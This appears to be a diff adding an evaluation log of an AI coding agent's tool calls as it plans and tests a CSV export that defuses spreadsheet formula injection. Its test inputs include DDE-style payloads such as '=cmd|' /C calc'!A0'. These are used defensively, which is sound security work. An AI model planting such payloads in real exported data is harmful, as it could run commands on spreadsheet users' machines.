+        "command": "cd /tmp && python3 - <<'EOF'\nimport csv, io\nrow = 'name,total\\r\\nAcme;=1+1;,3\\r\\n'\nfor r in csv.reader(io.StringIO(row, newline=\"\"), delimiter=\";\"): print(r)\n# QUOTE_NONNUMERIC / QUOTE_ALL mitigation check under ';' parsing\nfor q in (csv.QUOTE_ALL, csv.QUOTE_NONNUMERIC):\n    b = io.StringIO(); w = csv.writer(b, lineterminator=\"\\r\\n\", quoting=q)\n    w.writerow([\"name\",\"total\"]); w.writerow([\"Acme;=1+1;\", 3]); w.writerow([\"a\", \"b;=1+1\"])\n    print(repr(b.getvalue()))\n    for r in csv.reader(io.StringIO(b.getvalue(), newline=\"\"), delimiter=\";\"): print(\"  \", r)\nEOF",
+        "path": "",
+        "agent": null,
+        "success": true
+      },
+      {
+        "name": "bash",
+        "command": "cd <tmp>/T/cng-eval-ixhv5qx3/plan-into-session-folder/trial-1/ws; python3 --version; ls /opt/homebrew/bin/python3.* /usr/local/bin/python3.* 2>/dev/null; which -a python3; git status --short --untracked-files=no; echo \"---\"; git check-ignore -v src/__pycache__ 2>&1; ls -la",
+        "path": "",
+        "agent": null,
+        "success": true
+      },
+      {
+        "name": "bash",
+        "command": "/usr/bin/python3 --version; for v in 3.10 3.11 3.12 3.13 3.14; do /opt/homebrew/bin/python$v --version; done",
+        "path": "",
+        "agent": null,
+        "success": true
+      },
+      {
+        "name": "bash",
+        "command": "cat <<'PYEOF' | python3 - 2>&1 | tail -5\nprint(\"noop\")\nPYEOF\nfor PY in /usr/bin/python3 /opt/homebrew/bin/python3.10 /opt/homebrew/bin/python3.14; do\nfor STAGE in stub m1 m1+m2tests m2; do\nSTAGE=$STAGE $PY - <<'PYEOF' 2>&1 | grep -E \"^(FAIL|ERROR):|^Ran|^OK|^FAILED|TypeError\" | sed \"s/^/[$STAGE] /\"\nimport os, sys, types, csv, io, unittest\nSTAGE = os.environ[\"STAGE\"]\nSTUB = '''\nimport csv, io\ndef to_pdf(rows):\n    lines = [\"%PDF-fake\"] + [\", \".join(f\"{key}={value}\" for key, value in row.items()) for row in rows]\n    return \"\\\\n\".join(lines).encode()\ndef to_csv(rows: list) -> bytes:\n    rows = list(rows)\n    fieldnames = list(dict.fromkeys(key for row in rows for key in row))\n    if not fieldnames:\n        return b\"\"\n    lines = [\",\".join(map(str, fieldnames))]\n    lines += [\",\".join(\"\" if row.get(k) is None else str(row.get(k)) for k in fieldnames) for row in rows]\n    return (\"\\\\r\\\\n\".join(lines) + \"\\\\r\\\\n\").encode(\"utf-8\")\n'''\nM1 = '''\nimport csv, io\ndef to_pdf(rows):\n    lines = [\"%PDF-fake\"] + [\", \".join(f\"{key}={value}\" for key, value in row.items()) for row in rows]\n    return \"\\\\n\".join(lines).encode()\ndef to_csv(rows: list) -> bytes:\n    rows = list(rows)\n    fieldnames = list(dict.fromkeys(key for row in rows for key in row))\n    if not fieldnames:\n        return b\"\"\n    buffer = io.StringIO()\n    writer = csv.writer(buffer, lineterminator=\"\\\\r\\\\n\", quoting=csv.QUOTE_MINIMAL)\n    writer.writerow(fieldnames)\n    for row in rows:\n        writer.writerow([row.get(name, \"\") for name in fieldnames])\n    return buffer.getvalue().encode(\"utf-8\")\n'''\nM2 = '''\nimport csv, io\n_FORMULA_PREFIXES = (\"=\", \"+\", \"-\", \"@\", \"\\\\t\", \"\\\\r\")\ndef _cell(value, spreadsheet_safe: bool):\n    if spreadsheet_safe and isinstance(value, str) and value.startswith(_FORMULA_PREFIXES):\n        return \"'\" + value\n    return value\ndef to_pdf(rows):\n    lines = [\"%PDF-fake\"] + [\", \".join(f\"{key}={value}\" for key, value in row.items()) for row in rows]\n    return \"\\\\n\".join(lines).encode()\ndef to_csv(rows: list, *, spreadsheet_safe: bool = True) -> bytes:\n    rows = list(rows)\n    fieldnames = list(dict.fromkeys(key for row in rows for key in row))\n    if not fieldnames:\n        return b\"\"\n    buffer = io.StringIO()\n    writer = csv.writer(buffer, lineterminator=\"\\\\r\\\\n\", quoting=csv.QUOTE_MINIMAL)\n    writer.writerow([_cell(name, spreadsheet_safe) for name in fieldnames])\n    for row in rows:\n        writer.writerow([_cell(row.get(name, \"\"), spreadsheet_safe) for name in fieldnames])\n    return buffer.getvalue().encode(\"utf-8\")\n'''\ncode = {\"stub\": STUB, \"m1\": M1, \"m1+m2tests\": M1, \"m2\": M2}[STAGE]\nmod = types.ModuleType(\"exp\"); exec(code, mod.__dict__)\nto_csv, to_pdf = mod.to_csv, mod.to_pdf\n\nclass ToPdf(unittest.TestCase):\n    def test_renders_one_line_per_row(self):\n        doc = to_pdf([{\"name\": \"a\", \"total\": 1}, {\"name\": \"b\", \"total\": 2}]).decode()\n        self.assertEqual(doc.splitlines(), [\"%PDF-fake\", \"name=a, total=1\", \"name=b, total=2\"])\n\ndef parse(b): return list(csv.reader(io.StringIO(b.decode(\"utf-8\"), newline=\"\")))\n\nclass ToCsv(unittest.TestCase):\n    def test_quotes_field_containing_comma(self):\n        self.assertEqual(to_csv([{\"name\": \"Acme, Inc.\", \"total\": 3}]), b'name,total\\r\\n\"Acme, Inc.\",3\\r\\n')\n    def test_leaves_plain_fields_unquoted(self):\n        self.assertEqual(to_csv([{\"name\": \"a\", \"total\": 1}, {\"name\": \"b\", \"total\": 2}]), b\"name,total\\r\\na,1\\r\\nb,2\\r\\n\")\n    def test_quotes_header_containing_comma(self):\n        self.assertEqual(to_csv([{\"x,y\": 1}]), b'\"x,y\"\\r\\n1\\r\\n')\n    def test_escapes_embedded_quotes_and_line_breaks(self):\n        self.assertEqual(to_csv([{\"name\": 'say \"hi\"'}, {\"name\": \"line\\nbreak\"}]), b'name\\r\\n\"say \"\"hi\"\"\"\\r\\n\"line\\nbreak\"\\r\\n')\n    def test_header_is_union_of_keys_in_first_seen_order(self):\n        self.assertEqual(to_csv([{\"a\": 1}, {\"b\": 2}]), b\"a,b\\r\\n1,\\r\\n,2\\r\\n\")\n    def test_none_becomes_empty_field(self):\n        self.assertEqual(to_csv([{\"name\": \"a\", \"total\": None}]), b\"name,total\\r\\na,\\r\\n\")\n    def test_single_empty_field_is_written_as_empty_quotes(self):\n        self.assertEqual(to_csv([{\"note\": None}]), b'note\\r\\n\"\"\\r\\n')\n    def test_empty_rows_returns_empty_bytes(self):\n        self.assertEqual(to_csv([]), b\"\")\n    def test_rows_without_keys_return_empty_bytes(self):\n        self.assertEqual(to_csv([{}, {}]), b\"\")\n    def test_accepts_one_shot_iterator(self):\n        rows = [{\"name\": \"a\", \"total\": 1}, {\"name\": \"b\", \"total\": 2}]\n        self.assertEqual(to_csv(iter(rows)), to_csv(rows)); self.assertEqual(to_csv(iter([])), b\"\")\n    def test_round_trips_through_csv_reader(self):\n        rows = [{\"name\": \"Acme, Inc.\", \"note\": 'say \"hi\"'}, {\"name\": \"Z\u00fcrich\", \"note\": \"line\\nbreak\"}]\n        self.assertEqual(parse(to_csv(rows)), [[\"name\", \"note\"], [\"Acme, Inc.\", 'say \"hi\"'], [\"Z\u00fcrich\", \"line\\nbreak\"]])\n\nif STAGE in (\"m1+m2tests\", \"m2\"):\n    def test_prefixes_formula_like_strings(self):\n        for prefix in (\"=\", \"+\", \"-\", \"@\", \"\\t\", \"\\r\"):\n            with self.subTest(prefix=prefix):\n                self.assertEqual(parse(to_csv([{\"v\": prefix + \"1\"}]))[1], [\"'\" + prefix + \"1\"])\n    def test_does_not_prefix_numbers(self):\n        self.assertEqual(to_csv([{\"name\": \"=1+1\", \"n\": -5}]), b\"name,n\\r\\n'=1+1,-5\\r\\n\")\n    def test_prefixes_formula_like_header(self):\n        self.assertEqual(to_csv([{\"=x\": 1}]), b\"'=x\\r\\n1\\r\\n\")\n    def test_prefix_sits_inside_quotes(self):\n        self.assertEqual(to_csv([{\"v\": \"=SUM(A1,B1)\"}]), b\"v\\r\\n\\\"'=SUM(A1,B1)\\\"\\r\\n\")\n    def test_spreadsheet_safe_false_writes_values_exactly(self):\n        self.assertEqual(to_csv([{\"=x\": \"=1+1\"}], spreadsheet_safe=False), b\"=x\\r\\n=1+1\\r\\n\")\n    for f in [test_prefixes_formula_like_strings, test_does_not_prefix_numbers, test_prefixes_formula_like_header, test_prefix_sits_inside_quotes, test_spreadsheet_safe_false_writes_values_exactly]:\n        setattr(ToCsv, f.__name__, f)\n    print(repr(to_csv([{\"v\": \"\\r1\"}])))\nunittest.main(argv=[\"x\", \"-v\"], exit=False)\nPYEOF\ndone; echo \"=== $PY\"; done",
+        "path": "",
+        "agent": null,
+        "success": true
+      },
+      {
+        "name": "bash",
+        "command": "python3 - <<'PYEOF'\nimport csv, io\n_FORMULA_PREFIXES = (\"=\", \"+\", \"-\", \"@\", \"\\t\", \"\\r\")\ndef _cell(value, spreadsheet_safe):\n    if spreadsheet_safe and isinstance(value, str) and value.startswith(_FORMULA_PREFIXES):\n        return \"'\" + value\n    return value\ndef to_csv(rows, *, spreadsheet_safe=True):\n    rows = list(rows)\n    fieldnames = list(dict.fromkeys(key for row in rows for key in row))\n    if not fieldnames: return b\"\"\n    b = io.StringIO(); w = csv.writer(b, lineterminator=\"\\r\\n\", quoting=csv.QUOTE_MINIMAL)\n    w.writerow([_cell(n, spreadsheet_safe) for n in fieldnames])\n    for r in rows: w.writerow([_cell(r.get(n, \"\"), spreadsheet_safe) for n in fieldnames])\n    return b.getvalue().encode()\nclass Obj:\n    def __str__(self): return \"=1+1\"\nprint(to_csv([{\"v\": Obj()}]))\nprint(to_csv([{\"v\": \"x;=cmd|' /C calc'!A0\"}]))\nprint(to_csv([{\"v\": \"-\"}, {\"v\": \"-5\"}, {\"v\": \"+44 20 7946 0000\"}, {\"v\": \"@alice\"}]))\nrows=[{\"v\": \"-5\"}]; print(list(csv.reader(io.StringIO(to_csv(rows).decode(), newline=\"\"))))\nPYEOF",
+        "path": "",
+        "agent": null,
+        "success": true
+      },
+      {
+        "name": "bash",
+        "command": "set -e\nSIM=$(mktemp -d /tmp/csvplan-sim.XXXX); cp -R Makefile AGENTS.md README.md src tests \"$SIM\"/; cd \"$SIM\"; rm -rf src/__pycache__ src/reports/__pycache__ tests/__pycache__\ncat > tests/test_export.py <<'EOF'\nimport csv\nimport io\nimport unittest\n\nfrom src.reports.export import to_csv, to_pdf\n\n\nclass ToPdf(unittest.TestCase):\n    def test_renders_one_line_per_row(self):\n        doc = to_pdf([{\"name\": \"a\", \"total\": 1}, {\"name\": \"b\", \"total\": 2}]).decode()\n        self.assertEqual(doc.splitlines(), [\"%PDF-fake\", \"name=a, total=1\", \"name=b, total=2\"])\n\n\ndef parse(data: bytes, delimiter: str = \",\"):\n    return list(csv.reader(io.StringIO(data.decode(\"utf-8\"), newline=\"\"), delimiter=delimiter))\n\n\nclass ToCsv(unittest.TestCase):\n    def test_quotes_field_containing_comma(self):\n        self.assertEqual(to_csv([{\"name\": \"Acme, Inc.\", \"total\": 3}]), b'name,total\\r\\n\"Acme, Inc.\",3\\r\\n')\n\n    def test_leaves_plain_fields_unquoted(self):\n        self.assertEqual(to_csv([{\"name\": \"a\", \"total\": 1}, {\"name\": \"b\", \"total\": 2}]), b\"name,total\\r\\na,1\\r\\nb,2\\r\\n\")\n\n    def test_quotes_header_containing_comma(self):\n        self.assertEqual(to_csv([{\"x,y\": 1}]), b'\"x,y\"\\r\\n1\\r\\n')\n\n    def test_escapes_embedded_quotes_and_line_breaks(self):\n        self.assertEqual(to_csv([{\"name\": 'say \"hi\"'}, {\"name\": \"line\\nbreak\"}]), b'name\\r\\n\"say \"\"hi\"\"\"\\r\\n\"line\\nbreak\"\\r\\n')\n\n    def test_header_is_union_of_keys_in_first_seen_order(self):\n        self.assertEqual(to_csv([{\"a\": 1}, {\"b\": 2}]), b\"a,b\\r\\n1,\\r\\n,2\\r\\n\")\n\n    def test_none_becomes_empty_field(self):\n        self.assertEqual(to_csv([{\"name\": \"a\", \"total\": None}]), b\"name,total\\r\\na,\\r\\n\")\n\n    def test_single_empty_field_is_written_as_empty_quotes(self):\n        self.assertEqual(to_csv([{\"note\": None}]), b'note\\r\\n\"\"\\r\\n')\n\n    def test_empty_rows_returns_empty_bytes(self):\n        self.assertEqual(to_csv([]), b\"\")\n\n    def test_rows_without_keys_return_empty_bytes(self):\n        self.assertEqual(to_csv([{}, {}]), b\"\")\n\n    def test_accepts_one_shot_iterator(self):\n        rows = [{\"name\": \"a\", \"total\": 1}, {\"name\": \"b\", \"total\": 2}]\n        self.assertEqual(to_csv(iter(rows)), to_csv(rows))\n        self.assertEqual(to_csv(iter([])), b\"\")\n\n    def test_round_trips_through_csv_reader(self):\n        rows = [{\"name\": \"Acme, Inc.\", \"note\": 'say \"hi\"'}, {\"name\": \"Z\u00fcrich\", \"note\": \"line\\nbreak\"}]\n        self.assertEqual(parse(to_csv(rows)), [[\"name\", \"note\"], [\"Acme, Inc.\", 'say \"hi\"'], [\"Z\u00fcrich\", \"line\\nbreak\"]])\n#M2\nEOF\ncat > /tmp/m2tests.txt <<'EOF'\n\n    def test_prefixes_formula_like_strings(self):\n        for prefix in (\"=\", \"+\", \"-\", \"@\", \"\\t\", \"\\r\"):\n            with self.subTest(prefix=prefix):\n                self.assertEqual(parse(to_csv([{\"v\": prefix + \"1\"}]))[1], [\"'\" + prefix + \"1\"])\n\n    def test_does_not_prefix_numbers(self):\n        self.assertEqual(to_csv([{\"name\": \"=1+1\", \"n\": -5}]), b\"name,n\\r\\n'=1+1,-5\\r\\n\")\n\n    def test_prefixes_formula_like_header(self):\n        self.assertEqual(to_csv([{\"=x\": 1}]), b\"'=x\\r\\n1\\r\\n\")\n\n    def test_prefix_sits_inside_quotes(self):\n        self.assertEqual(to_csv([{\"v\": \"=SUM(A1,B1)\"}]), b\"v\\r\\n\\\"'=SUM(A1,B1)\\\"\\r\\n\")\n\n    def test_prefixes_formula_after_semicolon(self):\n        data = to_csv([{\"v\": \"a;=1+1;\"}])\n        self.assertEqual(data, b\"v\\r\\na;'=1+1;\\r\\n\")\n        cells = [cell for row in parse(data, delimiter=\";\") for cell in row]\n        self.assertFalse([cell for cell in cells if cell.startswith((\"=\", \"+\", \"-\", \"@\", \"\\t\", \"\\r\"))])\n\n    def test_prefixes_text_of_non_string_values(self):\n        class Name:\n            def __str__(self):\n                return \"=1+1\"\n\n        self.assertEqual(to_csv([{\"v\": Name()}]), b\"v\\r\\n'=1+1\\r\\n\")\n\n    def test_spreadsheet_safe_false_writes_values_exactly(self):\n        self.assertEqual(to_csv([{\"=x\": \"a;=1+1\"}], spreadsheet_safe=False), b\"=x\\r\\na;=1+1\\r\\n\")\nEOF\npython3 - <<'EOF'\np=\"src/reports/export.py\"; s=open(p).read()\ns=s.replace('\"\"\"Export report rows.\"\"\"\\n','\"\"\"Export report rows.\"\"\"\\n\\nimport csv\\nimport io\\n',1)\ns+='''\n\ndef to_csv(rows: list[dict]) -> bytes:\n    rows = list(rows)\n    fieldnames = list(dict.fromkeys(key for row in rows for key in row))\n    if not fieldnames:\n        return b\"\"\n    lines = [\",\".join(map(str, fieldnames))]\n    lines += [\",\".join(\"\" if row.get(k) is None else str(row.get(k)) for k in fieldnames) for row in rows]\n    return (\"\\\\r\\\\n\".join(lines) + \"\\\\r\\\\n\").encode(\"utf-8\")\n'''\nopen(p,\"w\").write(s)\nEOF\necho \"=== STEP 2 (stub)\"; make verify 2>&1 | grep -E '^(FAIL|ERROR):|^Ran|^OK|^FAILED' || true\npython3 - <<'EOF'\np=\"src/reports/export.py\"; s=open(p).read()\ni=s.index(\"\\n\\ndef to_csv\"); s=s[:i]+'''\n\n\ndef to_csv(rows: list[dict]) -> bytes:\n    \"\"\"Render rows as UTF-8 CSV with a header row.\"\"\"\n    rows = list(rows)\n    fieldnames = list(dict.fromkeys(key for row in rows for key in row))\n    if not fieldnames:\n        return b\"\"\n    buffer = io.StringIO()\n    writer = csv.writer(buffer, lineterminator=\"\\\\r\\\\n\", quoting=csv.QUOTE_MINIMAL)\n    writer.writerow(fieldnames)\n    for row in rows:\n        writer.writerow([row.get(name, \"\") for name in fieldnames])\n    return buffer.getvalue().encode(\"utf-8\")\n'''\nopen(p,\"w\").write(s)\nEOF\necho \"=== STEP 3\"; make verify 2>&1 | grep -E '^(FAIL|ERROR):|^Ran|^OK|^FAILED' || true\npython3 - <<'EOF'\np=\"tests/test_export.py\"; s=open(p).read().replace(\"#M2\\n\", open(\"/tmp/m2tests.txt\").read()); open(p,\"w\").write(s)\nEOF\necho \"=== STEP 4\"; make verify 2>&1 | grep -E '^(FAIL|ERROR):|^Ran|^OK|^FAILED|TypeError' || true\ncat > src/reports/export.py <<'EOF'\n\"\"\"Export report rows.\"\"\"\n\nimport csv\nimport io\nimport numbers\n\n_FORMULA_PREFIXES = (\"=\", \"+\", \"-\", \"@\", \"\\t\", \"\\r\")\n\n\ndef _cell(value, spreadsheet_safe: bool):\n    \"\"\"Return a CSV cell value, defusing text a spreadsheet would run as a formula.\"\"\"\n    if not spreadsheet_safe or value is None or isinstance(value, numbers.Number):\n        return value\n    # Excel in some locales starts a new cell at every \";\", so check each piece.\n    pieces = str(value).split(\";\")\n    return \";\".join(\"'\" + piece if piece.startswith(_FORMULA_PREFIXES) else piece for piece in pieces)\n\n\ndef to_pdf(rows: list[dict]) -> bytes:\n    \"\"\"Render rows as a minimal PDF-like document, one line per row.\"\"\"\n    lines = [\"%PDF-fake\"] + [\", \".join(f\"{key}={value}\" for key, value in row.items()) for row in rows]\n    return \"\\n\".join(lines).encode()\n\n\ndef to_csv(rows: list[dict], *, spreadsheet_safe: bool = True) -> bytes:\n    \"\"\"Render rows as UTF-8 CSV with a header row, or b\"\" when there are no columns.\n\n    Columns are every key seen across all rows, in first-seen order. Fields\n    containing a comma, double quote, or line break are wrapped in double quotes.\n    When spreadsheet_safe is true, any non-numeric value or column name whose text\n    (or any \";\"-separated part of it) starts with =, +, -, @, tab, or carriage\n    return gets a leading ' so spreadsheets show it as text instead of a formula.\n    \"\"\"\n    rows = list(rows)\n    fieldnames = list(dict.fromkeys(key for row in rows for key in row))\n    if not fieldnames:\n        return b\"\"\n    buffer = io.StringIO()\n    writer = csv.writer(buffer, lineterminator=\"\\r\\n\", quoting=csv.QUOTE_MINIMAL)\n    writer.writerow([_cell(name, spreadsheet_safe) for name in fieldnames])\n    for row in rows:\n        writer.writerow([_cell(row.get(name, \"\"), spreadsheet_safe) for name in fieldnames])\n    return buffer.getvalue().encode(\"utf-8\")\nEOF\necho \"=== STEP 5\"; make verify 2>&1 | grep -E '^(FAIL|ERROR):|^Ran|^OK|^FAILED' || true\necho \"=== STEP 6\"\npython3 -c 'from src.reports.export import to_csv; print(to_csv([{\"name\": \"Acme, Inc.\", \"total\": 3}]))'\npython3 -c 'from src.reports.export import to_csv; print(to_csv([{\"name\": \"=1+1\", \"n\": -5}]))'\npython3 -c 'from src.reports.export import to_csv; print(to_csv([{\"name\": \"Acme;=cmd|x!A0\", \"n\": True, \"f\": -1.5}]), to_csv([{\"v\": \"\"}]), to_csv([{\"v\": \"-5\"}]))'\ncd /tmp && rm -rf \"$SIM\" /tmp/m2tests.txt; echo \"sim removed\"",
+        "path": "",
+        "agent": null,
+        "success": true
+      },
+      {
+        "name": "bash",
+        "command": "rm ~/.copilot/session-state/<session>/files/plans/reports-csv-export/execplan.md; date -u +%H:%MZ",
+        "path": "",
+        "agent": null,
+        "success": true
+      },
+      {
+        "name": "create",
+        "command": "",
+        "path": "~/.copilot/session-state/<session>/files/plans/reports-csv-export/execplan.md",
+        "agent": null,
+        "success": true
+      },
+      {
+        "name": "edit",
+        "command": "",
+        "path": "~/.copilot/session-state/<session>/files/plans/reports-csv-export/execplan.md",
+        "agent": null,
+        "success": true
+      },
+      {
+        "name": "bash",
+        "command": "rm -rf src/__pycache__ src/reports/__pycache__ tests/__pycache__ && git status --short && echo \"clean\"; ls /tmp | grep csvplan-sim || echo \"no sims left\"",
+        "path": "",
+        "agent": null,
+        "success": true
+      },
+      {
+        "name": "grep",
+        "command": "",
+        "path": "",
+        "agent": null,
+        "success": true
+      }
+    ],
+    "skill_invocations": [
+      {
+        "name": "cng-plan"
+      }
+    ],
+    "command_invocations": [],
+    "usage": {
+      "premium_requests": 15,
+      "duration_ms": 938388
+    }
+  }
+]
